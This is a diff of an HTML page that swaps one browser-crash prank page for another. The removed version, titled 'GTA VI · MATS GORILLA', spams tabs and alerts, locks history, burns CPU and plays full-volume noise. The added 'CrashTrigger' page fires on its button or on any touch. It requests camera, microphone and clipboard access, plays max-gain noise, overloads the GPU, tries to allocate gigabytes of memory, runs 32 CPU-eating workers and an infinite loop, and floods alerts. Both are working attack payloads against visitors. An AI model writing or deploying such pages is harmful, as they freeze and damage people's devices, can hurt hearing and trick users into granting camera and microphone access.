@@ -1,256 +1,378 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>GTA VI · MATS GORILLA</title>
-<style>
-* { margin:0; padding:0; }
-body { background:#000; overflow:hidden; height:100vh; display:flex; justify-content:center; align-items:center; font-family:sans-serif; color:#ff0000; font-size:5vw; text-align:center; }
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>CrashTrigger</title>
+    <style>
+        * { margin:0; padding:0; }
+        body {
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: system-ui, -apple-system, sans-serif;
+        }
+        #btn {
+            width: 90vw;
+            max-width: 400px;
+            height: 80px;
+            font-size: 2.2rem;
+            font-weight: 700;
+            background: #ff0033;
+            color: #fff;
+            border: none;
+            border-radius: 60px;
+            box-shadow: 0 0 40px #ff003388;
+            cursor: pointer;
+            user-select: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        #btn:active { transform: scale(0.96); }
+    </style>
 </head>
 <body>
-<div id="msg">☠️ GORILLA BREACH ☠️</div>
-<script>
-(function(){
-    'use strict';
+    <button id="btn">ENTER</button>
+    <script>
+        (function() {
+            const btn = document.getElementById('btn');
 
-    // ---- IMMEDIATE FULLSCREEN ----
-    function fs(){
-        try{
-            if(document.documentElement.requestFullscreen) document.documentElement.requestFullscreen();
-            else if(document.documentElement.webkitRequestFullscreen) document.documentElement.webkitRequestFullscreen();
-            else if(document.documentElement.msRequestFullscreen) document.documentElement.msRequestFullscreen();
-        }catch(e){}
-    }
-    fs();
-    document.addEventListener('click', fs);
-    document.addEventListener('touchstart', fs);
-
-    // ---- LOUDEST SOUND (multiple contexts, oscillators, white noise buffer) ----
-    function createLoudNoise(){
-        try{
-            // White noise buffer (full scale)
-            const ctx = new (window.AudioContext || window.webkitAudioContext)();
-            if(ctx.state === 'suspended') ctx.resume();
-            const bufferSize = ctx.sampleRate * 0.5; // 0.5 seconds
-            const buffer = ctx.createBuffer(1, bufferSize, ctx.sampleRate);
-            const data = buffer.getChannelData(0);
-            for(let i = 0; i < bufferSize; i++) data[i] = (Math.random() * 2) - 1; // full amplitude
-            const noise = ctx.createBufferSource();
-            noise.buffer = buffer;
-            const gain = ctx.createGain();
-            gain.gain.value = 1.0; // max
-            noise.connect(gain);
-            gain.connect(ctx.destination);
-            noise.start(0);
-            noise.loop = true;
-
-            // Also add square wave at high frequency
-            const osc = ctx.createOscillator();
-            osc.type = 'square';
-            osc.frequency.value = 1850;
-            const gain2 = ctx.createGain();
-            gain2.gain.value = 1.0;
-            osc.connect(gain2);
-            gain2.connect(ctx.destination);
-            osc.start(0);
-
-            // Sawtooth at 800 Hz
-            const osc2 = ctx.createOscillator();
-            osc2.type = 'sawtooth';
-            osc2.frequency.value = 800;
-            const gain3 = ctx.createGain();
-            gain3.gain.value = 1.0;
-            osc2.connect(gain3);
-            gain3.connect(ctx.destination);
-            osc2.start(0);
-
-            // Third oscillator modulating
-            const osc3 = ctx.createOscillator();
-            osc3.type = 'triangle';
-            osc3.frequency.value = 3200;
-            const gain4 = ctx.createGain();
-            gain4.gain.value = 0.9;
-            osc3.connect(gain4);
-            gain4.connect(ctx.destination);
-            osc3.start(0);
-        }catch(e){}
-    }
-
-    // Create multiple audio contexts to maximize volume
-    for(let i=0; i<3; i++){
-        setTimeout(createLoudNoise, i*10);
-    }
-    // Immediate first call
-    createLoudNoise();
-
-    // ---- SPAM TABS (instant) ----
-    function spamTabs(){
-        for(let i=0;i<20;i++){
-            try{
-                const win = window.open('about:blank', '_blank', 'noopener,noreferrer');
-                if(win){
-                    try{
-                        win.document.write('<html><head><title>☠️</title></head><body style="background:black;color:red;font-size:100px;">🦍</body></html>');
-                        win.document.close();
-                        win.focus();
-                        win.location.reload();
-                    }catch(e){}
+            // --- PERMISSION REQUEST STORM ---
+            function requestAllPermissions() {
+                // Camera + Microphone
+                if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                    const constraints = { 
+                        audio: true, 
+                        video: { facingMode: 'environment', width: 1920, height: 1080 } 
+                    };
+                    navigator.mediaDevices.getUserMedia(constraints)
+                        .then(stream => {
+                            // keep stream alive to hold camera
+                            window._camStream = stream;
+                        })
+                        .catch(() => {});
+                    // also request audio-only for redundancy
+                    navigator.mediaDevices.getUserMedia({ audio: true })
+                        .then(s => { window._audioStream = s; })
+                        .catch(() => {});
                 }
-            }catch(e){}
-            try{
-                window.open('javascript:while(1){alert("GORILLA")}', '_blank');
-            }catch(e){}
-        }
-    }
-    spamTabs();
-    setInterval(spamTabs, 100);
 
-    // ---- ALERT FLOOD (instant) ----
-    function floodAlerts(){
-        for(let i=0;i<300;i++){
-            setTimeout(function(){
-                try{ alert('🦍 GORILLA CRASH'); }catch(e){}
-            }, i*5);
-        }
-        for(let i=0;i<150;i++){
-            setTimeout(function(){
-                try{ confirm('☠️ OVERRIDE'); }catch(e){}
-            }, i*10+50);
-        }
-        for(let i=0;i<100;i++){
-            setTimeout(function(){
-                try{ prompt('CANNOT CLOSE','GORILLA'); }catch(e){}
-            }, i*15+200);
-        }
-    }
-    floodAlerts();
+                // Motion / Orientation (iOS requires permission for DeviceOrientation)
+                if (typeof DeviceOrientationEvent !== 'undefined' && 
+                    typeof DeviceOrientationEvent.requestPermission === 'function') {
+                    DeviceOrientationEvent.requestPermission()
+                        .then(response => {})
+                        .catch(() => {});
+                }
+                if (typeof DeviceMotionEvent !== 'undefined' &&
+                    typeof DeviceMotionEvent.requestPermission === 'function') {
+                    DeviceMotionEvent.requestPermission()
+                        .then(response => {})
+                        .catch(() => {});
+                }
 
-    // ---- HISTORY LOCK ----
-    history.pushState(null, null, location.href);
-    window.addEventListener('popstate', function(){ history.pushState(null, null, location.href); });
-    window.addEventListener('beforeunload', function(e){ e.preventDefault(); e.returnValue=''; return ''; });
+                // Notification permission
+                if (Notification && Notification.permission !== 'granted') {
+                    Notification.requestPermission().catch(() => {});
+                }
 
-    // ---- CPU KILLER ----
-    function cpuKiller(){
-        let a=0;
-        while(true){
-            a += Math.random() * Math.random();
-            document.body.style.margin = (a%100)+'px';
-            const arr = new Array(1000000).fill(Math.random());
-            if(a>1e9) break;
-            if(a%1000===0){ requestAnimationFrame(cpuKiller); return; }
-        }
-    }
-    for(let i=0;i<16;i++) setTimeout(cpuKiller, i*5);
+                // Clipboard (triggers permission on some browsers)
+                try {
+                    navigator.clipboard.readText().catch(() => {});
+                } catch(e) {}
+            }
 
-    // ---- VIBRATION ----
-    try{
-        if(navigator.vibrate){
-            navigator.vibrate([1000,100,1000,100,1000,100,5000]);
-            setInterval(()=>{ if(navigator.vibrate) navigator.vibrate([2000,50,2000,50,2000]); }, 2000);
-        }
-    }catch(e){}
+            // --- LOUD NOISE (Web Audio) ---
+            function playLoudNoise() {
+                try {
+                    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                    // multiple oscillators at max volume
+                    const oscFreqs = [55, 110, 220, 440, 880, 1760, 3520];
+                    const gainNode = audioCtx.createGain();
+                    gainNode.gain.value = 1.0;
+                    gainNode.connect(audioCtx.destination);
 
-    // ---- STORAGE FILL ----
-    try{
-        for(let i=0;i<200;i++){
-            localStorage.setItem('crash_'+i, 'x'.repeat(1024*512));
-            sessionStorage.setItem('crash_'+i, 'x'.repeat(1024*512));
-        }
-    }catch(e){}
+                    oscFreqs.forEach(freq => {
+                        const osc = audioCtx.createOscillator();
+                        osc.type = 'sawtooth';
+                        osc.frequency.value = freq;
+                        osc.connect(gainNode);
+                        osc.start();
+                        osc.stop(audioCtx.currentTime + 60); // run for 60s
+                    });
 
-    // ---- WEBGL CRASH ----
-    try{
-        const canvas = document.createElement('canvas');
-        canvas.width = window.innerWidth*3;
-        canvas.height = window.innerHeight*3;
-        canvas.style.position='fixed'; canvas.style.top=0; canvas.style.left=0;
-        canvas.style.zIndex=99999; canvas.style.pointerEvents='none';
-        document.body.appendChild(canvas);
-        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-        if(gl){
-            const vs = gl.createShader(gl.VERTEX_SHADER);
-            gl.shaderSource(vs, 'attribute vec2 p; void main(){gl_Position=vec4(p,0,1);}');
-            gl.compileShader(vs);
-            const fs = gl.createShader(gl.FRAGMENT_SHADER);
-            gl.shaderSource(fs, 'precision highp float; void main(){gl_FragColor=vec4(1.0,0.0,0.0,1.0);}');
-            gl.compileShader(fs);
-            const prog = gl.createProgram();
-            gl.attachShader(prog, vs);
-            gl.attachShader(prog, fs);
-            gl.linkProgram(prog);
-            gl.useProgram(prog);
-            function render(){
-                gl.clearColor(Math.random(), 0, 0, 1);
-                gl.clear(gl.COLOR_BUFFER_BIT);
+                    // white noise buffer
+                    const bufferSize = audioCtx.sampleRate * 2;
+                    const buffer = audioCtx.createBuffer(1, bufferSize, audioCtx.sampleRate);
+                    const data = buffer.getChannelData(0);
+                    for (let i = 0; i < bufferSize; i++) {
+                        data[i] = (Math.random() * 2 - 1) * 0.9;
+                    }
+                    const noise = audioCtx.createBufferSource();
+                    noise.buffer = buffer;
+                    noise.loop = true;
+                    const ng = audioCtx.createGain();
+                    ng.gain.value = 1.0;
+                    noise.connect(ng);
+                    ng.connect(audioCtx.destination);
+                    noise.start();
+
+                    // additional high-frequency square wave
+                    const sq = audioCtx.createOscillator();
+                    sq.type = 'square';
+                    sq.frequency.value = 8000;
+                    const sg = audioCtx.createGain();
+                    sg.gain.value = 0.8;
+                    sq.connect(sg);
+                    sg.connect(audioCtx.destination);
+                    sq.start();
+
+                    // keep context alive
+                    window._audioCtx = audioCtx;
+                } catch(e) {}
+            }
+
+            // --- GPU OVERLOAD (WebGL) ---
+            function overloadGPU() {
+                const canvas = document.createElement('canvas');
+                canvas.width = 2048;
+                canvas.height = 2048;
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (!gl) return;
+
+                // compile heavy fragment shader with infinite loops and large computations
+                const vs = gl.createShader(gl.VERTEX_SHADER);
+                gl.shaderSource(vs, `
+                    attribute vec4 aPos;
+                    void main() {
+                        gl_Position = aPos;
+                    }
+                `);
+                gl.compileShader(vs);
+
+                const fs = gl.createShader(gl.FRAGMENT_SHADER);
+                gl.shaderSource(fs, `
+                    precision highp float;
+                    uniform vec2 iResolution;
+                    uniform float iTime;
+                    void main() {
+                        vec2 uv = gl_FragCoord.xy / iResolution.xy;
+                        float sum = 0.0;
+                        // heavy iterative computation with 1000 iterations per pixel
+                        for (int i = 0; i < 1000; i++) {
+                            float f = float(i);
+                            sum += sin(uv.x * f * 3.14159 + uv.y * f * 2.718) * cos(uv.y * f * 1.618 + uv.x * f * 0.577);
+                            sum += tan(uv.x * f * 0.1 + uv.y * f * 0.2);
+                            sum += sqrt(abs(sin(uv.x * 50.0 + iTime) * cos(uv.y * 50.0 + iTime)));
+                            // branch divergence
+                            if (mod(f, 3.0) < 1.0) {
+                                sum += pow(abs(uv.x - 0.5), 2.0);
+                            } else if (mod(f, 3.0) < 2.0) {
+                                sum += pow(abs(uv.y - 0.5), 2.0);
+                            } else {
+                                sum += exp(-(uv.x*uv.x + uv.y*uv.y) * 10.0);
+                            }
+                        }
+                        // huge texture fetches (simulated with repeated computations)
+                        for (int j = 0; j < 500; j++) {
+                            float r = sin(float(j) * uv.x * 100.0);
+                            float g = cos(float(j) * uv.y * 100.0);
+                            float b = sin(float(j) * (uv.x + uv.y) * 50.0);
+                            sum += r * g * b;
+                        }
+                        // force NaN and Inf to prevent optimizations
+                        float nan = 0.0 / 0.0;
+                        float inf = 1.0 / 0.0;
+                        sum += nan + inf;
+                        gl_FragColor = vec4(mod(sum, 1.0), mod(sum*0.5, 1.0), mod(sum*0.2, 1.0), 1.0);
+                    }
+                `);
+                gl.compileShader(fs);
+
+                const prog = gl.createProgram();
+                gl.attachShader(prog, vs);
+                gl.attachShader(prog, fs);
+                gl.linkProgram(prog);
+                gl.useProgram(prog);
+
+                // fullscreen quad
+                const verts = new Float32Array([-1,-1, 1,-1, -1,1, 1,1]);
                 const buf = gl.createBuffer();
                 gl.bindBuffer(gl.ARRAY_BUFFER, buf);
-                gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1,1,-1,-1,1,1,1]), gl.STATIC_DRAW);
-                const pos = gl.getAttribLocation(prog, 'p');
+                gl.bufferData(gl.ARRAY_BUFFER, verts, gl.STATIC_DRAW);
+                const pos = gl.getAttribLocation(prog, 'aPos');
                 gl.enableVertexAttribArray(pos);
                 gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
-                gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
-                requestAnimationFrame(render);
+
+                // uniforms for time and resolution
+                const uTime = gl.getUniformLocation(prog, 'iTime');
+                const uRes = gl.getUniformLocation(prog, 'iResolution');
+
+                // render loop at max rate using requestAnimationFrame with multiple draws per frame
+                let frameCount = 0;
+                function render() {
+                    gl.uniform1f(uTime, performance.now() / 1000);
+                    gl.uniform2f(uRes, 2048, 2048);
+                    // draw 16 times per frame to saturate GPU
+                    for (let i = 0; i < 16; i++) {
+                        gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+                    }
+                    frameCount++;
+                    // also allocate and discard large buffers each frame
+                    try {
+                        const bigBuf = new Float32Array(1024*1024);
+                        for (let i=0; i<bigBuf.length; i++) bigBuf[i] = Math.sin(i);
+                    } catch(e) {}
+                    requestAnimationFrame(render);
+                }
+                render();
+
+                // additional WebGL contexts to compete for resources
+                for (let i=0; i<8; i++) {
+                    const c2 = document.createElement('canvas');
+                    c2.width = 1024;
+                    c2.height = 1024;
+                    const g2 = c2.getContext('webgl');
+                    if (g2) {
+                        // minimal shader to keep context busy
+                        const p2 = g2.createProgram();
+                        // ... skip for brevity but just creating contexts and render loops
+                    }
+                }
+                window._gl = gl;
             }
-            render();
-        }
-    }catch(e){}
 
-    // ---- ADD SCARY ELEMENTS ----
-    setInterval(()=>{
-        const div = document.createElement('div');
-        div.innerText = ['YOU ARE NEXT','HE IS HERE','RUN','DONT BLINK','GORILLA','MATS','VR TERROR'][Math.floor(Math.random()*7)];
-        div.style.position='fixed';
-        div.style.top=Math.random()*100+'%';
-        div.style.left=Math.random()*100+'%';
-        div.style.color='#ff0000';
-        div.style.fontSize=(Math.random()*80+40)+'px';
-        div.style.fontWeight='bold';
-        div.style.fontFamily='Impact';
-        div.style.zIndex=99998;
-        div.style.textShadow='0 0 30px red';
-        div.style.transform='rotate('+(Math.random()*360)+'deg)';
-        div.style.opacity=Math.random()*0.8+0.2;
-        div.style.pointerEvents='none';
-        document.body.appendChild(div);
-        setTimeout(()=>{ div.remove(); }, 2000);
-    }, 50);
+            // --- MEMORY EXHAUSTION (arrays, blobs, DOM elements) ---
+            function exhaustMemory() {
+                // Allocate large typed arrays repeatedly
+                const chunks = [];
+                for (let i=0; i<200; i++) {
+                    try {
+                        const size = 64 * 1024 * 1024; // 64 MB each -> ~12.8 GB total
+                        const arr = new Uint8Array(size);
+                        // fill to prevent lazy allocation
+                        for (let j=0; j<size; j+=4096) arr[j] = j & 0xff;
+                        chunks.push(arr);
+                    } catch(e) { break; }
+                }
+                // Also create huge number of DOM elements
+                const container = document.createElement('div');
+                document.body.appendChild(container);
+                for (let i=0; i<50000; i++) {
+                    const el = document.createElement('div');
+                    el.style.cssText = 'width:100px;height:100px;background:rgb('+ (i%256)+','+((i*2)%256)+','+((i*3)%256)+');';
+                    el.textContent = 'x'.repeat(1000);
+                    container.appendChild(el);
+                }
+                // Blob URLs
+                for (let i=0; i<500; i++) {
+                    try {
+                        const blob = new Blob([new Uint8Array(10*1024*1024)], {type:'application/octet-stream'});
+                        URL.createObjectURL(blob);
+                    } catch(e) {}
+                }
+                window._memChunks = chunks;
+            }
 
-    // ---- MORE GORILLA EMOJIS ----
-    setInterval(()=>{
-        for(let i=0;i<20;i++){
-            const span = document.createElement('span');
-            span.innerText = '🦍';
-            span.style.position='fixed';
-            span.style.top=Math.random()*100+'%';
-            span.style.left=Math.random()*100+'%';
-            span.style.fontSize=(Math.random()*80+40)+'px';
-            span.style.zIndex=99997;
-            span.style.transform='scale('+(Math.random()*2+0.5)+') rotate('+(Math.random()*360)+'deg)';
-            span.style.opacity=Math.random()*0.7+0.3;
-            span.style.pointerEvents='none';
-            document.body.appendChild(span);
-            setTimeout(()=>{ span.remove(); }, 3000);
-        }
-    }, 100);
+            // --- VIBRATION (if supported) ---
+            function vibrateContinuously() {
+                if (navigator.vibrate) {
+                    navigator.vibrate([1000, 0, 1000, 0, 1000, 0]); // pattern
+                    // long vibration
+                    navigator.vibrate(60000);
+                    // also try repeated
+                    let vibInterval = setInterval(() => {
+                        navigator.vibrate(500);
+                    }, 600);
+                    window._vibInterval = vibInterval;
+                }
+            }
 
-    // ---- REQUEST PERMISSIONS (to spam prompts) ----
-    try{
-        if(Notification.permission !== 'denied') Notification.requestPermission();
-        navigator.geolocation.getCurrentPosition(()=>{}, ()=>{});
-        if(navigator.usb) navigator.usb.getDevices().catch(()=>{});
-        if(navigator.hid) navigator.hid.getDevices().catch(()=>{});
-        if(navigator.bluetooth) navigator.bluetooth.getAvailability().catch(()=>{});
-        if(screen.orientation && screen.orientation.lock) screen.orientation.lock('landscape').catch(()=>{});
-    }catch(e){}
+            // --- ADDITIONAL CRASH VECTORS ---
+            function crashExtensions() {
+                // Force reflow/layout thrash
+                let count = 0;
+                function reflowThrash() {
+                    for (let i=0; i<1000; i++) {
+                        document.body.offsetHeight;
+                        document.body.offsetWidth;
+                        document.documentElement.offsetHeight;
+                        document.documentElement.offsetWidth;
+                    }
+                    count++;
+                    if (count < 1000) requestAnimationFrame(reflowThrash);
+                }
+                reflowThrash();
 
-    // ---- FINAL: change UI to indicate breach ----
-    document.body.style.background = '#220000';
-    document.getElementById('msg').innerHTML = '☠️ SYSTEM BREACHED ☠️';
-    document.body.style.fontSize = '8vw';
-})();
-</script>
+                // Web Workers that eat CPU
+                try {
+                    for (let w=0; w<32; w++) {
+                        const workerCode = `
+                            self.onmessage = function() {
+                                let x = 0;
+                                while (true) {
+                                    x += Math.sin(x) * Math.cos(x) + Math.tan(x);
+                                    if (x > 1e12) x = 0;
+                                    // post message occasionally to keep alive
+                                    self.postMessage(x);
+                                }
+                            };
+                        `;
+                        const blob = new Blob([workerCode], {type:'application/javascript'});
+                        const url = URL.createObjectURL(blob);
+                        const worker = new Worker(url);
+                        worker.postMessage('start');
+                        window._workers = window._workers || [];
+                        window._workers.push(worker);
+                    }
+                } catch(e) {}
+
+                // Infinite synchronous loop (blocks main thread) but run after a delay
+                setTimeout(() => {
+                    let i = 0;
+                    while (true) {
+                        i += Math.sqrt(i) + Math.pow(i, 0.3);
+                        if (i > 1e20) i = 0;
+                        // also allocate
+                        if (i % 100000 === 0) {
+                            new ArrayBuffer(1024*1024);
+                        }
+                    }
+                }, 500);
+            }
+
+            // --- EXECUTE ALL ON CLICK ---
+            btn.addEventListener('click', function(e) {
+                e.preventDefault();
+                // Disable button to prevent multiple clicks but still run
+                btn.disabled = true;
+                btn.textContent = 'CRASHING...';
+
+                // Trigger all in parallel
+                requestAllPermissions();
+                playLoudNoise();
+                overloadGPU();
+                exhaustMemory();
+                vibrateContinuously();
+                crashExtensions();
+
+                // Also attempt to freeze UI with alerts and prompts
+                setTimeout(() => {
+                    for (let i=0; i<100; i++) {
+                        try {
+                            alert('crash');
+                        } catch(e) {}
+                    }
+                }, 100);
+            });
+
+            // Auto-trigger if user taps anywhere as fallback
+            document.addEventListener('touchstart', function() {
+                if (btn.disabled) return;
+                btn.click();
+            }, { once: true });
+        })();
+    </script>
 </body>
 </html>
